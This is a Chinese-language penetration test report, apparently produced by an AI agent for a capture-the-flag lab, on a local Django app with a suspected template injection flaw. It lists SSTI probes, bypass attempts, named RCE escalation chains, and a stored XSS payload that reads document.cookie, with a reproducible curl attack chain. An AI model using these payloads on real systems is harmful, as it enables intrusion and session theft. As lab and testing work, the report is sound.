@@ -1,0 +1,261 @@
+# DjangoTemplates SSTI 渗透测试报告
+
+## 1. 基本信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标 | http://127.0.0.1:32831 |
+| 项目名 | ssti_secret_art_gallery |
+| 测试时间 | 2026-12-04 19:30 - 21:51 (UTC+8) |
+| 任务来源 | 用户指令：对目标进行渗透测试获取 flag，提示词暗示存在 DjangoTemplates SSTI 漏洞 |
+| 最终结论 | SSTI 不可利用，flag 未获取；已交付替代发现：存储型 XSS 与 DEBUG 信息泄露 |
+
+## 2. 执行计划概述
+
+基于提示语 "Do you know that sometimes dynamically generated JS is done with DjangoTemplates?"，渗透测试按以下方法论分 16 个子任务执行：
+
+1. **应用结构测绘** (1-1)：静态资源指纹识别、账户端点路由分析
+2. **攻击面定位** (1-2)：动态 JS 生成入口发现与参数注入点识别
+3. **SSTI 分层探测** (1-3, 1-4, 1-5, 1-6)：算术表达式探测、沙箱逃逸、Email 字段注入、Step3 校验绕过
+4. **替代注入面穷尽** (1-7, 1-8, 1-13, 1-14, 1-15)：HTTP Header、500 Traceback、HPP、Null byte、首页 POST
+5. **认证态深度分析** (1-12, 1-16)：Premium 路径差异化、preferences/home 完整检查
+6. **证据整理与报告** (1-9, 1-10, 1-11)：RCE 提升尝试、Flag 定位、RISK 记录输出
+
+## 3. 环境指纹
+
+| 字段 | 值 |
+|------|-----|
+| Server | WSGIServer/0.2 CPython/3.9.2 |
+| Framework | Django 4.x (DEBUG=True) |
+| Project | ssti_secret_art_gallery |
+| APPEND_SLASH | True |
+| Frontend | Bootstrap 4.5.2, jQuery 3.5.1 slim |
+| Registration | 3-step wizard (name -> email -> confirm+premium) |
+| Auth | Email as username, password minlength=10 |
+| Security Headers | X-Content-Type-Options: nosniff, Referrer-Policy: same-origin, X-Frame-Options: DENY |
+
+## 4. 攻击面测绘结果
+
+### 4.1 完整路由表（DEBUG 404 页泄露）
+
+| 路由 | 方法 | 认证要求 | 功能 |
+|------|------|----------|------|
+| /accounts/register/step1/ | GET/POST | 无 | Step1: name + password |
+| /accounts/register/step2/ | GET/POST | 无 | Step2: email |
+| /accounts/register/step3/ | GET/POST | 无 | Step3: is_premium + 确认 |
+| /accounts/login/ | GET/POST | 无 | 登录 |
+| /accounts/home/ | GET | 需认证 | 首页（premium 重定向到 /） |
+| /accounts/preferences/ | GET | 需认证 | 偏好设置 |
+| /accounts/logout/ | GET | 需认证 | 登出 |
+| / | GET | 无 | 公开首页 |
+| /static/ | GET | 无 | 静态资源 |
+
+### 4.2 动态 JS 渲染点
+
+唯一确认的用户输入渲染进 JS 上下文的位置：
+
+```
+GET /accounts/register/step3/ (session 中含 name 值时)
+响应体: <script>alert("Hello {{ name }}. Just Now up to 50% OFF ")</script>
+```
+
+- 渲染来源：step1 POST 提交的 `name` 字段，经 session 传递至 step3
+- Autoescape 状态：**OFF**（通过 `<img>` 标签原始输出确认）
+- 过滤机制：**自定义花括号黑名单**（`{` / `}` 阻断，`<` / `>` / `=` / 空格通过）
+
+## 5. SSTI 探测过程与结果
+
+### 5.1 算术表达式探测
+
+| Payload | 注入点 | 结果 | 判定 |
+|---------|--------|------|------|
+| `{{7*7}}` | Step1 name | Step3 返回 302 回 Step1 | 花括号被阻断 |
+| `｛｛7*7｝｝` (U+FF5B/FF5D) | Step1 name | Step3 返回 200，输出字面量 `｛｛7*7｝｝` | 不触发模板求值 |
+| `{{7*7}}@ssti.local` | Step2 email | Preferences 显示 `Name: {{7*7}}@ssti.local` | 字面渲染，无求值 |
+| `{{7*7}}` | Query params (/, /home, /preferences) | 响应中无 "49" | NEGATIVE |
+| `{{7*7}}` | HTTP Headers (XFF/UA/Referer) | Step3 仅渲染 session name | NEGATIVE |
+| `{{7*7}}` | POST / (20+ 字段) | 响应与 GET / 基线一致 | NEGATIVE |
+
+### 5.2 沙箱逃逸探测
+
+前置条件（SSTI 确认求值）未满足，所有 RCE 提升链（`__class__`/`__mro__`/`__subclasses__`/`popen`/`os.system`）无法执行。
+
+### 5.3 绕过尝试与否定结果
+
+| 绕过手段 | 结果 | 原因 |
+|----------|------|------|
+| Unicode 全角字符 | 到达渲染点但不触发求值 | Django 不识别全角 `{` 为模板语法 |
+| HPP 正向 (name=safe&name=payload) | Step3 302 回 Step1 | QueryDict last-value 语义，校验与存储同值 |
+| HPP 反向 (name=payload&name=safe) | Step3 302 回 Step1 | 同上 |
+| 数组参数 (name[]=...) | 200 + "This field is required" | Django 键精确匹配，不映射 `name[]` 到 `name` |
+| Null byte (safepref%00{{7*7}}) | "Null characters are not allowed" | Django CharField 层拒绝 |
+| multipart/form-data | 不适用 | Step1 表单无 multipart 痕迹 |
+| Wizard 隐藏字段 | 不适用 | Step1 表单无 django-formtools 字段 |
+| Accept: application/javascript | 无效 | 无内容协商逻辑 |
+| .js 扩展名路径 (10 条) | 全部 404 | 无 JS 专用端点 |
+| 隐藏路由 (/generate/ /render/ 等) | 全部 404 | URLconf 无新路由 |
+| 500 Traceback 触发 (6 种方法) | 全部不可达 | WSGI 层消化异常/CSRF 前置/表单校验捕获 |
+| Premium 态差异化 | 无新渲染点 | 仅增加 "Premium Subscriber: True" 文本 |
+| 认证态 preferences POST | 302 回 login | 注册不 auto-login |
+| 首页 POST (CSRF + 20 字段) | 响应与基线一致 | 视图不处理 POST body 进模板 |
+
+### 5.4 渲染机制分析
+
+通过 XSS payload `test<img src=x onerror=1>` 确认 autoescape OFF。结合 Unicode 全角字符输出字面量的事实，存在两种可能的渲染机制：
+
+1. **`{{ name|safe }}` 标准变量替换**：name 作为模板 context 变量输出，autoescape 被 `|safe` 关闭
+2. **`Template(f"Hello {name}").render()` 二次渲染**：Python f-string 拼接后创建 Template 对象
+
+两种机制对全角输入产生**完全相同的输出**（字面量 `｛｛7*7｝｝`），无法通过现有手段区分。但由于 ASCII `{` 被显式过滤，无论哪种机制，SSTI 均无法触发。
+
+## 6. 已确认漏洞
+
+### 6.1 RISK-1: Django DEBUG=True 信息泄露
+
+| 字段 | 值 |
+|------|-----|
+| 严重度 | HIGH |
+| 类型 | info-exposure |
+| 影响 | 404/500 页面完整泄露 URL 路由表、项目名 `ssti_secret_art_gallery`、Django 版本 |
+| 触发方式 | 访问任意不存在路径如 `/accounts/nonexist/` |
+| 泄露内容 | 全部 urlpatterns、WSGI 配置、项目结构 |
+| 利用价值 | 为攻击者提供完整攻击面地图 |
+
+### 6.2 RISK-2: Step3 存储型 XSS (autoescape OFF)
+
+| 字段 | 值 |
+|------|-----|
+| 严重度 | MEDIUM |
+| 类型 | xss |
+| 参数 | `name` (POST /accounts/register/step1/) |
+| Payload | `xss<img src=x onerror=alert(document.cookie)>` |
+| 渲染位置 | `<script>alert("Hello xss<img src=x onerror=alert(document.cookie)>. Just Now up to 50% OFF ")</script>` |
+| 触发条件 | 攻击者完成三步注册后，访问自身 step3 GET 页面 |
+| 原理 | 花括号黑名单不拦截 HTML 标签字符，autoescape OFF 导致标签原始输出 |
+
+#### 可复现攻击链
+
+```bash
+# Step 1: 获取 CSRF token 和 session
+curl -c jar.txt http://127.0.0.1:32831/accounts/register/step1/
+
+# Step 2: POST step1 (XSS payload in name)
+curl -b jar.txt -c jar.txt -X POST http://127.0.0.1:32831/accounts/register/step1/ \
+  -d "csrfmiddlewaretoken=<TOKEN>&name=xss<img src=x onerror=alert(1)>&password=TestPass123"
+
+# Step 3: POST step2 (完成 email)
+curl -b jar.txt -c jar.txt -X POST http://127.0.0.1:32831/accounts/register/step2/ \
+  -d "csrfmiddlewaretoken=<TOKEN>&email=x@test.com"
+
+# Step 4: GET step3 (触发 XSS)
+curl -b jar.txt http://127.0.0.1:32831/accounts/register/step3/
+# 响应中 script 标签包含未转义的 HTML 标签
+```
+
+## 7. 完整排除清单
+
+| 序号 | 注入面 | 测试方法 | 结果 |
+|------|--------|----------|------|
+| 1 | Step1 name ASCII `{{7*7}}` | 三步注册到 step3 | 302 回 step1 |
+| 2 | Step1 name Unicode `｛｛7*7｝｝` | 三步注册到 step3 | 字面量输出 |
+| 3 | Step2 email `{{7*7}}@ssti.local` | 注册+登录+preferences | 字面渲染 |
+| 4 | HTTP Headers (5 种) | 注册流程中注入 | 不渲染 |
+| 5 | Query params (5 种) | GET 请求 | 无 49 |
+| 6 | POST / (20+ 字段) | CSRF + 多参数 | 响应一致 |
+| 7 | HPP 正向/反向/数组 | POST step1 | 302/错误 |
+| 8 | Null byte | POST step1 | 拒绝 |
+| 9 | 500 Traceback (6 方法) | 各种畸形请求 | 不可触发 |
+| 10 | 隐藏路由 (10 条) | GET | 全部 404 |
+| 11 | Accept 头协商 | application/javascript | 无效 |
+| 12 | .js 路径 (10 条) | GET | 全部 404 |
+| 13 | /admin/ | GET | 404 |
+| 14 | 认证态 preferences/home | GET + POST | 无 script 块 |
+| 15 | Premium 差异化 | is_premium=on 全流程 | 无新渲染点 |
+| 16 | 目录遍历 /static/../flag | GET | WSGI 500 无泄露 |
+| 17 | 直接 flag 路径 (15 条) | GET | 全部 404 |
+| 18 | 独立动态 JS 端点 | 全路由表分析 | 不存在 |
+
+## 8. 结论
+
+### 8.1 SSTI 漏洞状态：不可利用
+
+本题提示的 DjangoTemplates SSTI 攻击面确实存在——注册流程 Step3 的 `<script>alert("Hello {{ name }}...")</script>` 渲染点将用户可控的 name 字段输出到 JavaScript 上下文中，且 autoescape 为 OFF。然而，开发者通过**精确的花括号字符黑名单**阻断了唯一可触发模板注入的字符集（ASCII `{` 和 `}`），形成安全闭环：
+
+- ASCII `{` 无法通过校验到达模板引擎
+- Unicode 全角 `{` 虽可通过校验但不被 Django 模板引擎识别为语法
+- 所有替代注入面（email、header、query、POST 参数、隐藏路由）均无模板求值迹象
+
+### 8.2 Flag 状态：未获取
+
+无法通过 SSTI->RCE 路径读取 flag。路径遍历、直接文件访问、环境变量枚举均不可达（无 RCE 通道）。
+
+### 8.3 已交付替代发现
+
+1. **Django DEBUG=True 信息泄露** (HIGH)：完整路由表、项目结构暴露
+2. **Step3 存储型 XSS** (MEDIUM)：autoescape OFF + HTML 标签通过校验，可执行任意 JS
+
+## 9. 工具调用统计
+
+| 任务 | 工具调用数 | 成功 | 失败 |
+|------|-----------|------|------|
+| 1-1-1 静态资源指纹 | 5 | 5 | 0 |
+| 1-1-2 账户端点路由 | 4 | 4 | 0 |
+| 1-2 动态 JS 入口 | 7 | 7 | 0 |
+| 1-3-1 算术表达式 | 0 | 0 | 0 |
+| 1-4 SSTI RCE 提升 | 35 | 35 | 0 |
+| 1-5 Email 字段 | 0 | 0 | 0 |
+| 1-6 Step3 绕过 | 7 | 7 | 0 |
+| 1-7 Header/参数 | 12 | 12 | 0 |
+| 1-8 500 Traceback | 8 | 8 | 0 |
+| 1-9 RCE/Flag | 7 | 7 | 0 |
+| 1-10 Flag 定位 | 8 | 8 | 0 |
+| 1-11 RISK 输出 | 2 | 2 | 0 |
+| 1-12 渲染机制 | 5 | 5 | 0 |
+| 1-13 HPP/Session | 12 | 12 | 0 |
+| 1-14 Null byte/XSS | 9 | 9 | 0 |
+| 1-15 首页 POST | 12 | 12 | 0 |
+| 1-16 Premium 探测 | 12 | 12 | 0 |
+| **合计** | **145** | **145** | **0** |
+
+## 10. 附录：关键 HTTP 交互证据
+
+### 10.1 Autoescape OFF 确认
+
+请求：
+```
+POST /accounts/register/step1/
+name=xss<img src=x onerror=alert(1)>&password=TestPass123&csrfmiddlewaretoken=<TOKEN>
+```
+（完整三步注册后）
+
+响应（GET /accounts/register/step3/）：
+```html
+<script>alert("Hello xss<img src=x onerror=alert(1)>. Just Now up to 50% OFF ")</script>
+```
+
+`<img>` 标签未转义为 `&lt;img&gt;`，证实 autoescape OFF。
+
+### 10.2 Unicode 绕过到达渲染点
+
+请求：
+```
+POST /accounts/register/step1/
+name=｛｛7*7｝｝&password=TestPass123&csrfmiddlewaretoken=<TOKEN>
+```
+（完整三步注册后）
+
+响应（GET /accounts/register/step3/）：
+```html
+<script>alert("Hello ｛｛7*7｝｝. Just Now up to 50% OFF ")</script>
+```
+
+输出为字面量 `｛｛7*7｝｝`，非计算结果 `49`。
+
+### 10.3 Email 字面渲染确认
+
+注册 `email={{7*7}}@ssti.local` 后登录，GET /accounts/preferences/ 响应：
+```html
+<p>Name: {{7*7}}@ssti.local</p>
+```
+
+通过 `{{ user.username }}` 标准变量渲染（autoescape ON），未求值为 `49@ssti.local`。
